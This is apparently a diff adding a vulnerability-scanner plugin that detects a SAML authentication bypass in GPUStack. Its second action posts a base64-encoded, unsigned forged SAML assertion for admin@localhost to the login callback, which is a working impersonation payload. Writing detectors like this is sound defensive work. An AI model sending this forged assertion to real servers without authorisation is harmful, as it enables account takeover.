@@ -1,0 +1,86 @@
+# proto-file: proto/templated_plugin.proto
+# proto-message: TemplatedPlugin
+
+###############
+# PLUGIN INFO #
+###############
+
+info: {
+  type: VULN_DETECTION
+  name: "GPUStack_CVE_2026_102894"
+  author: "mahajansanjay"
+  version: "1.0"
+}
+
+finding: {
+  main_id: {
+    publisher: "GOOGLE"
+    value: "CVE-2026-102894"
+  }
+  severity: CRITICAL
+  title: "GPUStack SAML Authentication Bypass / Capture-Replay (CVE-2026-102894)"
+  description: "GPUStack versions 0.7.1 through 2.2.1 contain an authentication bypass vulnerability in the SAML authentication callback endpoint (/auth/saml/callback). Due to missing cryptographic signature verification, audience/issuer validation, and assertion ID tracking, unauthenticated remote attackers can impersonate arbitrary users, provision new accounts, or replay captured SAML responses."
+  recommendation: "Upgrade GPUStack to version 2.2.2 or later to ensure proper validation of SAML responses."
+  related_id: {
+    publisher: "CVE"
+    value: "CVE-2026-102894"
+  }
+}
+
+config: {}
+
+###########
+# ACTIONS #
+###########
+
+actions: {
+  name: "fingerprint_gpustack"
+  http_request: {
+    method: GET
+    uri: "/"
+    response: {
+      http_status: 200
+      expect_any: {
+        conditions: [
+          { header: { name: "Server" } contains: "istio-envoy" },
+          { body: {} contains: "favicon" },
+          { body: {} contains: "id=\"root\"" },
+          { body: {} contains: "umi" }
+        ]
+      }
+    }
+  }
+}
+
+actions: {
+  name: "trigger_saml_auth_bypass"
+  http_request: {
+    method: POST
+    uri: "/auth/saml/callback"
+    headers: [
+      { name: "Content-Type" value: "application/x-www-form-urlencoded" }
+    ]
+    data: "SAMLResponse=PHNhbWxwOlJlc3BvbnNlIHhtbG5zOnNhbWxwPSJ1cm46b2FzaXM6bmFtZXM6dGM6U0FNTDoyLjA6cHJvdG9jb2wiPjxzYW1sOkFzc2VydGlvbiB4bWxuczpzYW1sPSJ1cm46b2FzaXM6bmFtZXM6dGM6U0FNTDoyLjA6YXNzZXJ0aW9uIj48c2FtbDpTdWJqZWN0PjxzYW1sOk5hbWVJRCByZXNvbHV0aW9uPSJ1c2VyIj5hZG1pbkBsb2NhbGhvc3Q8L3NhbWw6TmFtZUlEPjwvc2FtbDpTdWJqZWN0Pjjwvc2FtbDpBc3NlcnRpb24+PC9zYW1scDpSZXNwb25zZT4="
+    response: {
+      http_status: 200
+      expect_any: {
+        conditions: [
+          { header: { name: "Set-Cookie" } contains: "gpustack_session" },
+          { body: {} contains: "token" },
+          { body: {} contains: "access_token" }
+        ]
+      }
+    }
+  }
+}
+
+#############
+# WORKFLOWS #
+#############
+
+workflows: {
+  actions: [
+    "fingerprint_gpustack",
+    "trigger_saml_auth_bypass"
+  ]
+}
